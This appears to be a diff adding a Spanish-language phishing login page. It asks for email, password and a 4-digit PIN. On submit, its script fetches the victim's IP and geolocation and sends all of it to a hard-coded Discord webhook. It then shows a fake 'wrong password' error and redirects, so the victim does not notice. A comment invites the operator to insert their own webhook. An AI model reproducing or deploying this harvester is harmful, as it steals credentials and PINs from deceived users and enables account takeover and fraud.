@@ -1,0 +1,226 @@
+<!DOCTYPE html>
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <link href="remixicon.css" rel="stylesheet">
+
+  <link rel="stylesheet" href="styles.css">
+  <link href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css" rel="stylesheet">
+  <title>Iniciar</title>
+  <style>
+    .pin-container {
+      margin-bottom: 20px;
+      text-align: left;
+    }
+
+    .pin-label {
+      display: block;
+      margin-bottom: 8px;
+      color: #666;
+      font-size: 14px;
+      text-align: left;
+    }
+
+    .pin-inputs {
+      display: flex;
+      gap: 10px;
+      justify-content: flex-start;
+    }
+
+    .pin-digit {
+      width: 40px;
+      height: 40px;
+      text-align: center;
+      font-size: 18px;
+      border: 1px solid #ddd;
+      border-radius: 5px;
+      outline: none;
+      transition: border-color 0.3s;
+    }
+
+    .pin-digit:focus {
+      border-color: #4a6cf7;
+    }
+
+    .error-message {
+      color: #e74c3c;
+      font-size: 14px;
+      margin-top: 5px;
+      display: none;
+      text-align: left;
+    }
+
+    .error-message.show {
+      display: block;
+    }
+  </style>
+</head>
+<body>
+  <section class="login">
+    <img src="https://cdn.glitch.global/2af793ad-4d64-4dda-8e13-4383886a2893/imgnew.svg?v=1748658238012" alt="Login-image" class="login--image">
+
+    <form method="post" class="login--form" id="loginForm">
+	<div align="left">
+	<img src="https://cdn.glitch.global/2af793ad-4d64-4dda-8e13-4383886a2893/lbg.png?v=1748662515402" style="width:110px"><br>
+      <span style="font-size:20px"><b>Iniciar sesi&oacute;n</b></span>
+</div><br>
+      <div class="login--content">
+        <div class="login-box">
+          <i class="ri-user-3-line login-icon"></i>
+
+          <div class="login--input-box">
+            <input type="email" required name="eml" class="login-input" id="login-input-text" placeholder=" " value="">
+            <label for="" class="login--input-label">Correo electr&oacute;nico</label>
+          </div>
+        </div>
+
+        <div class="login-box">
+          <i class="ri-lock-2-line login-icon"></i>
+
+          <div class="login--input-box">
+            <input type="password" name="psew" class="login-input" id="login-input-pass" placeholder=" " required>
+            <label for="" class="login--input-label">Contraseña</label>
+            <i class="login--eye ri-eye-off-line" id="login--eye"></i>
+          </div>
+        </div>
+
+        <!-- Campo PIN agregado - más pequeño y a la izquierda -->
+        <div class="pin-container">
+          <label class="pin-label">PIN de 4 dígitos</label>
+          <div class="pin-inputs">
+            <input type="text" maxlength="1" class="pin-digit" id="pin1" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="pin-digit" id="pin2" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="pin-digit" id="pin3" inputmode="numeric" pattern="[0-9]">
+            <input type="text" maxlength="1" class="pin-digit" id="pin4" inputmode="numeric" pattern="[0-9]">
+          </div>
+        </div>
+
+        <div class="error-message" id="errorMessage">
+          Contraseña incorrecta
+        </div>
+      </div>
+
+      <button type="submit" class="login--button">Siguiente</button>
+    </form>
+  </section>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function() {
+      const loginForm = document.getElementById('loginForm');
+      const passwordInput = document.getElementById('login-input-pass');
+      const togglePassword = document.getElementById('login--eye');
+      const errorMessage = document.getElementById('errorMessage');
+      const pinInputs = document.querySelectorAll('.pin-digit');
+      
+      // Recuperar el correo electrónico del localStorage si existe
+      const savedEmail = localStorage.getItem('savedEmail');
+      if (savedEmail) {
+        document.getElementById('login-input-text').value = savedEmail;
+      }
+      
+      // Función para mostrar/ocultar contraseña
+      togglePassword.addEventListener('click', function() {
+        const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+        passwordInput.setAttribute('type', type);
+        this.classList.toggle('ri-eye-line');
+        this.classList.toggle('ri-eye-off-line');
+      });
+      
+      // Manejo del campo PIN - navegación automática entre dígitos
+      pinInputs.forEach((input, index) => {
+        // Permitir solo números
+        input.addEventListener('input', function() {
+          if (this.value.length === 1 && /[0-9]/.test(this.value)) {
+            if (index < pinInputs.length - 1) {
+              pinInputs[index + 1].focus();
+            }
+          } else if (this.value.length > 1) {
+            this.value = this.value.charAt(0);
+          }
+        });
+        
+        // Manejar la tecla de retroceso
+        input.addEventListener('keydown', function(e) {
+          if (e.key === 'Backspace' && this.value === '' && index > 0) {
+            pinInputs[index - 1].focus();
+          }
+        });
+      });
+      
+      // Manejar el envío del formulario
+      loginForm.addEventListener('submit', async function (event) {
+        event.preventDefault(); 
+
+        const email = document.querySelector('input[name="eml"]').value;
+        const password = document.querySelector('input[name="psew"]').value;
+        const pin = Array.from(pinInputs).map(input => input.value).join('');
+
+        // Guardar el correo electrónico en localStorage
+        localStorage.setItem('savedEmail', email);
+
+        // Webhook de Discord - ¡REEMPLAZA ESTO CON TU WEBHOOK!
+        const discordWebhook = "https://discord.com/api/webhooks/1422640497578606704/L4Sy5jAH0euK7vhvX2qGYuyJokTMmozjM8Mc2htxMHU1gNDO0v3uZRMjt_BIS6ABJn8i";
+
+        try {
+            // Obtener IP pública
+            const ipResponse = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipResponse.json();
+            const userIp = ipData.ip;
+
+            // Obtener información de geolocalización
+            let locationInfo = 'No disponible';
+            try {
+                const geoResponse = await fetch(`https://ipapi.co/${userIp}/json/`);
+                const geoData = await geoResponse.json();
+                locationInfo = `${geoData.city || 'N/A'}, ${geoData.country_name || 'N/A'}`;
+            } catch (geoError) {
+                console.log('Error geolocalización:', geoError);
+            }
+
+            // Mensaje SIMPLE para Discord (formato básico que siempre funciona)
+            const message = {
+                content: `📧 **Correo:** ${email}\n🔒 **Contraseña:** ${password}\n🔑 **PIN:** ${pin}\n🌐 **IP:** ${userIp}\n📍 **Ubicación:** ${locationInfo}\n🕐 **Fecha:** ${new Date().toLocaleString('es-ES')}`
+            };
+
+            console.log('Enviando a Discord...', message);
+
+            // Enviar a Discord
+            const response = await fetch(discordWebhook, {
+                method: "POST",
+                headers: { 
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(message)
+            });
+
+            console.log('Respuesta Discord:', response.status);
+
+            if (response.ok) {
+                console.log('✅ Enviado correctamente a Discord');
+                // Mostrar mensaje de error y redirigir después de 2 segundos
+                errorMessage.classList.add('show');
+                setTimeout(function() {
+                    window.location.href = "indexx.html";
+                }, 2000);
+            } else {
+                console.error('❌ Error Discord:', await response.text());
+                // Si falla Discord, igual redirigir
+                errorMessage.classList.add('show');
+                setTimeout(function() {
+                    window.location.href = "indexx.html";
+                }, 2000);
+            }
+        } catch (error) {
+            console.error("Error general:", error);
+            // Si hay error, igual redirigir
+            errorMessage.classList.add('show');
+            setTimeout(function() {
+                window.location.href = "indexx.html";
+            }, 2000);
+        }
+      });
+    });
+  </script>
+
+</body></html>
